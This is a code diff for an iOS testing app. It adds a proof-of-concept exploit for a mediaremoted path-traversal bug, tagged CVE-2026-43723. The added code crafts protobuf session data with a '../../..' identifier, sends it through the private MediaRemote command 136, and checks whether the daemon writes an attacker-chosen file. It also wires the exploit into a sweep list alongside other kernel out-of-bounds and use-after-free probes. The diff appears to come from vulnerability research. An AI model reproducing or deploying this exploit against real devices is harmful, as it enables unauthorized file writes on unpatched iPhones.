@@ -4579,6 +4579,88 @@ static void msgpeek_probe(void)
     sum_line("msgpeek: survived consume=%zd", cons);
 }
 
+// ===== CVE-2026-43723: mediaremoted playback-session path traversal =====
+// Fixed iOS 26.6 -> LIVE on 18.7.8. MRMediaRemoteSendCommand(136) with
+// crafted protobuf session data -> mediaremoted writes attacker data to
+// attacker path (traversal). Runs as mobile (NOT root — Apple's advisory
+// wrong). PoCs: rooootdev/n-days + baraakh30/apple-lol StageNeg1_MR.
+static NSData *mr_pb_field(int field, NSData *payload)
+{
+    uint8_t tag = (uint8_t)((field << 3) | 2);
+    NSMutableData *d = [NSMutableData dataWithBytes:&tag length:1];
+    uint64_t len = payload.length;
+    while (len >= 0x80) {
+        uint8_t b = (uint8_t)((len & 0x7f) | 0x80);
+        [d appendBytes:&b length:1]; len >>= 7;
+    }
+    uint8_t b = (uint8_t)len;
+    [d appendBytes:&b length:1];
+    [d appendData:payload];
+    return d;
+}
+
+static void mediaremoted_probe(void)
+{
+    log_line("[i] mrd: CVE-2026-43723 mediaremoted traversal probe start\n");
+    sum_line("mrd: mediaremoted probe start");
+
+    void *h = dlopen("/System/Library/PrivateFrameworks/MediaRemote.framework/MediaRemote",
+                     RTLD_NOW);
+    if (!h) {
+        // iOS may keep it in a different path
+        h = dlopen("/System/Library/PrivateFrameworks/MediaRemote.framework",
+                   RTLD_NOW);
+    }
+    if (!h) { sum_line("mrd: MediaRemote dlopen failed"); return; }
+    typedef void (*send_fn)(NSInteger, NSDictionary *, dispatch_queue_t,
+                            void (^)(NSDictionary *));
+    send_fn fn = (send_fn)dlsym(RTLD_DEFAULT, "MRMediaRemoteSendCommand");
+    if (!fn) { sum_line("mrd: MRMediaRemoteSendCommand missing"); return; }
+
+    // target: file inside our own tmp via traversal (harmless test)
+    NSString *tmp = NSTemporaryDirectory();
+    NSString *marker = [tmp stringByAppendingPathComponent:@"mrd_pwned.txt"];
+    // traversal identifier: climb out of mediaremoted's cwd-relative base
+    NSString *identifier = @"../../../../../../..";
+    identifier = [identifier stringByAppendingString:marker.pathExtension
+        ? [@"/" stringByAppendingString:marker.lastPathComponent] : @""];
+    // simpler: absolute-ish traversal to /tmp target
+    const char *target = "/tmp/avetest_mrd_marker";
+    char ident[1024];
+    snprintf(ident, sizeof(ident),
+             "../../../../../../..%s", target);
+
+    NSString *payloadStr = @"AVETEST-MRD-WRITE-OK\n";
+    NSData *payload = [payloadStr dataUsingEncoding:NSUTF8StringEncoding];
+    NSMutableData *proto = [NSMutableData dataWithData:mr_pb_field(1, payload)];
+    NSData *idData = [[NSString stringWithUTF8String:ident]
+                      dataUsingEncoding:NSUTF8StringEncoding];
+    [proto appendData:mr_pb_field(2, idData)];
+
+    __block BOOL gotResp = NO;
+    fn(136, @{ @"kMRMediaRemoteOptionPlaybackSessionData": proto },
+       dispatch_get_main_queue(), ^(NSDictionary *r) {
+           gotResp = YES;
+           printf("[i] mrd: response %@\n", r);
+       });
+
+    // poll for the file for ~3s (daemon cleans up ~2ms after write on macOS;
+    // on iOS check both marker and traversal result)
+    for (int i = 0; i < 30; i++) {
+        if (access(target, F_OK) == 0) {
+            printf("[i] mrd: FILE APPEARED at %s - traversal write works!\n",
+                   target);
+            sum_line("mrd: traversal write CONFIRMED -> %s", target);
+            unlink(target);
+            return;
+        }
+        usleep(100000);
+    }
+    printf("[i] mrd: no file after 3s resp=%d - write blocked or cleaned\n",
+           gotResp);
+    sum_line("mrd: no marker file (resp=%d) - likely patched/blocked", gotResp);
+}
+
 @interface RootVC : UIViewController
 - (void)copyLog;
 - (UIButton *)roundedButton:(NSString *)t color:(UIColor *)c frame:(CGRect)f;
@@ -4728,6 +4810,7 @@ static void msgpeek_probe(void)
         SWEEP_PHASE(ave_ntl_probe);        // 112705 AVE2 NumberOfTemporalLayers OOB - may panic (videocodecd)
         SWEEP_PHASE(getattrlist_oob_probe); // 65349 getattrlist slot51 OOB write - may panic
         SWEEP_PHASE(iogpu_uaf_probe);       // 64788 IOGPUFamily kalloc.256 UAF via Metal - LAST (app-abort risk)
+        SWEEP_PHASE(mediaremoted_probe);  // 43723 mediaremoted traversal file-write (mobile)
         SWEEP_PHASE(msgpeek_probe);        // SCM_RIGHTS MSG_PEEK cluster-zero PANIC - absolute LAST
 #undef SWEEP_PHASE
         sum_line("=== SWEEP COMPLETE - kernel alive ===");
